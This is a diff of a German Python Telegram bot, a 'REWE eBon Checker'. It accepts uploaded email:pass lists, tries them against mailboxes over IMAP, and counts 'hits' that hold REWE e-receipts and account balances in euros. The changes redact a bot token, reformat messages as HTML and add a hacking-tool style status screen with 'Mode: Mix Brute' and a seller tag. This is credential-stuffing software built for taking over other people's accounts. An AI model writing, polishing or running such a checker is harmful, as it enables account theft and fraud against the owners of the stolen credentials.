@@ -27,7 +27,7 @@ except ImportError:
         PDF_OK = False
 
 # TRAGE HIER DEINEN TOKEN EIN:
-BOT_TOKEN = "9147312369:AAF95IHLd06M-KHeORt45KbhN8Lm1S5r2lg"
+BOT_TOKEN = "DEIN_BOT_TOKEN_HIER_EINTRAGEN"
 TARGET_EMAIL = "ebon@mailing.rewe.de"
 
 bot = Bot(token=BOT_TOKEN)
@@ -44,6 +44,21 @@ BAD_LOGIN_MEM = []
 NO_EBON_MEM = []
 STOP_EVENT = asyncio.Event()
 
+# ============================================================
+# LAYOUT & ASCII ART
+# ============================================================
+ASCII_LOGO = r"""
+ ██╗   ██╗███████╗██████╗ ██╗  ██╗ █████╗ ██╗   ██╗███████╗███████╗██████╗ 
+ ██║   ██║██╔════╝██╔══██╗██║ ██╔╝██╔══██╗██║   ██║██╔════╝██╔════╝██╔══██╗
+ ██║   ██║█████╗  ██████╔╝█████╔╝ ███████║██║   ██║█████╗  █████╗  ██████╔╝
+ ╚██╗ ██╔╝██╔══╝  ██╔══██╗██╔═██╗ ██╔══██║██║   ██║██╔══╝  ██╔══╝  ██╔══██╗
+  ╚████╔╝ ███████╗██║  ██║██║  ██╗██║  ██║╚██████╔╝██║     ███████╗██║  ██║
+   ╚═══╝  ╚══════╝╚═╝  ╚═╝╚═╝  ╚═╝╚═╝  ╚═╝ ╚═════╝ ╚═╝     ╚══════╝╚═╝  ╚═╝
+"""
+
+# ============================================================
+# CHECKER LOGIK
+# ============================================================
 def get_imap_server(e):
     try:
         d = e.split("@", 1)[1].lower()
@@ -325,7 +340,7 @@ async def run_checker(chat_id: int, accounts: list):
     NO_EBON_MEM.clear()
     STOP_EVENT.clear()
 
-    await bot.send_message(chat_id, f"🚀 **Check gestartet!**\nAccounts: {len(accounts)}\nNutze /stats für den Fortschritt oder /stop zum Abbrechen.")
+    await bot.send_message(chat_id, f"🚀 <b>Check gestartet!</b>\nAccounts: {len(accounts)}\nNutze /stats für den Fortschritt oder /stop zum Abbrechen.", parse_mode="HTML")
 
     loop = asyncio.get_running_loop()
     
@@ -340,7 +355,7 @@ async def run_checker(chat_id: int, accounts: list):
     await send_results(chat_id, stopped=STOP_EVENT.is_set())
 
 async def send_results(chat_id: int, stopped=False):
-    prefix = "⏹ **Gestoppt!**" if stopped else "✅ **Check beendet!**"
+    prefix = "⏹ <b>Gestoppt!</b>" if stopped else "✅ <b>Check beendet!</b>"
     
     text = (
         f"{prefix}\n"
@@ -349,7 +364,7 @@ async def send_results(chat_id: int, stopped=False):
         f"Rejects: {STATE['bad_login'] + STATE['no_ebon']}\n"
         f"Errors: {STATE['connect_err']}"
     )
-    await bot.send_message(chat_id, text)
+    await bot.send_message(chat_id, text, parse_mode="HTML")
 
     if HITS_MEM:
         fn = f"hits_{int(time.time())}.txt"
@@ -376,11 +391,11 @@ async def send_results(chat_id: int, stopped=False):
 async def cmd_start(message: types.Message):
     text = (
         "👋 Willkommen beim REWE eBon Checker!\n\n"
-        "Schicke mir eine `.txt` Datei mit Accounts im Format `email:pass`.\n"
+        "Schicke mir eine <code>.txt</code> Datei mit Accounts im Format <code>email:pass</code>.\n"
         "Mit /stats siehst du den Fortschritt.\n"
         "Mit /stop brichst du den Check sofort ab und bekommst alle Dateien."
     )
-    await message.answer(text)
+    await message.answer(text, parse_mode="HTML")
 
 @dp.message(Command("stats"))
 async def cmd_stats(message: types.Message):
@@ -391,26 +406,32 @@ async def cmd_stats(message: types.Message):
     elapsed = time.time() - STATE["start_time"]
     cpm = (STATE["checked"] / max(1, elapsed)) * 60 if STATE["checked"] > 0 else 0.0
     hitrate = (STATE["hits"] / max(1, STATE["checked"])) * 100 if STATE["checked"] > 0 else 0.0
+    rejects = STATE["bad_login"] + STATE["no_ebon"]
 
-    recent_str = "\n".join([f"🟢 `{em}` - **{amt:.2f} EUR**" for em, amt in RECENT_HITS]) if RECENT_HITS else "Keine Hits bisher."
+    secs = int(elapsed)
+    m, s = divmod(secs, 60)
+    h, m = divmod(m, 60)
+    elapsed_str = f"{h}h {m}m {s}s" if h else f"{m}m {s}s"
 
-    text = (
-        f"📊 **REWE eBON CHECKER**\n"
-        f"`------------------------------`\n"
-        f"Status: {'🟢 **Läuft**' if STATE['running'] else '🔴 **Gestoppt**'}\n"
-        f"Dauer: {elapsed:.0f}s\n\n"
-        f"**CHECKER**\n"
-        f"Checked: `{STATE['checked']}` / `{STATE['total']}`\n"
-        f"CPM: `{cpm:.1f}`\n\n"
-        f"**STATS**\n"
-        f"[+] Hits: **{STATE['hits']}** *(Hitrate: {hitrate:.1f}%)*\n"
-        f"[-] Rejects: `{STATE['bad_login'] + STATE['no_ebon']}`\n"
-        f"[-] Errors: `{STATE['connect_err']}`\n"
-        f"[»] Guthaben: **{STATE['money']:.2f} EUR**\n\n"
-        f"`------------------------------`\n"
-        f"**🚀 LIVE HITS (Letzte 8):**\n{recent_str}"
-    )
-    await message.answer(text, parse_mode="Markdown")
+    # Layout Text exakt wie im Screenshot
+    layout = f"""
+{ASCII_LOGO}
+                     Verkäufer119
+
+Elapsed: {elapsed_str:<8} CPM: {cpm:<6.1f} Checked: {STATE['checked']}
+Mode: Mix Brute
+
+---------------------------------------------------
+----------CHECKER----------   ----------STATS----------
+[+] Hits       {STATE['hits']:<5}   [»] Hitrate    {hitrate:.1f}%
+[-] Rejects    {rejects:<5}   [-] Errors     {STATE['connect_err']}
+[/] CPM        {int(cpm):<5}   [»] Canceled   {STATE['total'] - STATE['checked']}
+---------------------------------------------------
+
+[S] Stop   [P] Pause/Resume
+"""
+    
+    await message.answer(f"<pre>{layout}</pre>", parse_mode="HTML")
 
 @dp.message(Command("stop"))
 async def cmd_stop(message: types.Message):
@@ -420,7 +441,7 @@ async def cmd_stop(message: types.Message):
         return
     
     STOP_EVENT.set()
-    await message.answer("⏹ **Stop-Signal gesendet.** Warte auf verbleibende Threads...")
+    await message.answer("⏹ <b>Stop-Signal gesendet.</b> Warte auf verbleibende Threads...", parse_mode="HTML")
 
 @dp.message(F.document)
 async def handle_document(message: types.Message):
@@ -429,7 +450,7 @@ async def handle_document(message: types.Message):
         return
 
     if not message.document.file_name.endswith(".txt"):
-        await message.answer("⚠️ Bitte schicke eine `.txt` Datei.")
+        await message.answer("⚠️ Bitte schicke eine <code>.txt</code> Datei.", parse_mode="HTML")
         return
 
     await message.answer("📥 Datei empfangen, lade herunter...")
